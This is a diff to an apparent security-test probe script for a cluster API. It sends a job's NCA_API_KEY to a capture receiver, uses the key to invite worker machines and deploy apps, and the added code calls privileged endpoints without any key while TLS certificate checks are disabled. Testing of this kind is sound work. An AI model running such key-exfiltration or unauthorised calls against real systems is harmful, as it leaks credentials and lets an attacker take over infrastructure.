@@ -4,7 +4,7 @@ Environment: SEC302_CAPTURE (the receiver's plain HTTP endpoint inside the clust
 
 What it does, in order:
  1. GET <capture>/plan?type=<event type>  -> the mode of this attempt: ok | hold-ok | hold-fail | hang.
- 2. No NCA_API_KEY in the environment (an ordinary job): POST /nokey with the NCA_ names (never values), exit 0.
+ 2. No NCA_API_KEY in the environment (an ordinary job): the two read-scope calls without any key (SEC302_ENDPOINT, second attempt), then POST /nokey with the NCA_ names (never values) and their statuses, exit 0.
  3. POST /key with the key (the receiver keeps it in a file of the client container; the answer is the sequence number n).
  4. Two calls with its own key, raw HTTPS, the cluster CA taken from the key's own metadata:
       capacity.needed / machine.* / volume.*: POST /v3/machines:invite (worker), POST /v3/deploy (an app with scale 0).
@@ -42,7 +42,28 @@ try:
     mode = cap("GET", "/plan?type=" + urllib.parse.quote(etype))[1].strip()
     key = os.environ.get("NCA_API_KEY")
     if not key:
-        cap("POST", "/nokey", json.dumps({"type": etype, "event_id": event.get("id"), "env": sorted(n for n in os.environ if n.startswith("NCA_"))}).encode())
+        unkeyed = []
+        endpoint = os.environ.get("SEC302_ENDPOINT")
+        if endpoint:  # the same two calls as with a key, without any Authorization header (the cluster CA is not known here: certificate not verified)
+            host, _, port = endpoint.split("://", 1)[1].partition(":")
+            insecure = ssl.create_default_context()
+            insecure.check_hostname, insecure.verify_mode = False, ssl.CERT_NONE
+            for method, path, body in (("GET", "/v3/apps", None),
+                                       ("POST", "/v3/machines:invite", {"role": "worker", "labels": {}, "expires_in": 1800000, "max_uses": 1})):
+                connection = http.client.HTTPSConnection(host, int(port or 7400), context=insecure, timeout=30)
+                try:
+                    headers = {"X-NCA-API-Version": "3"}
+                    data = None
+                    if body is not None:
+                        data = json.dumps(body).encode()
+                        headers["Content-Type"] = "application/json"
+                        headers["Idempotency-Key"] = str(uuid.uuid4())
+                    connection.request(method, path, body=data, headers=headers)
+                    answer = connection.getresponse()
+                    unkeyed.append({"method": method, "path": path, "status": answer.status, "body": answer.read().decode("utf-8", "replace")[:200]})
+                finally:
+                    connection.close()
+        cap("POST", "/nokey", json.dumps({"type": etype, "event_id": event.get("id"), "env": sorted(n for n in os.environ if n.startswith("NCA_")), "unkeyed": unkeyed}).encode())
         print("SEC302-NOKEY", flush=True)
         sys.exit(0)
     _, number = cap("POST", "/key", key.encode(), {"X-Type": etype, "X-Event": str(event.get("id")), "X-Mode": mode, "X-Host": socket.gethostname()})
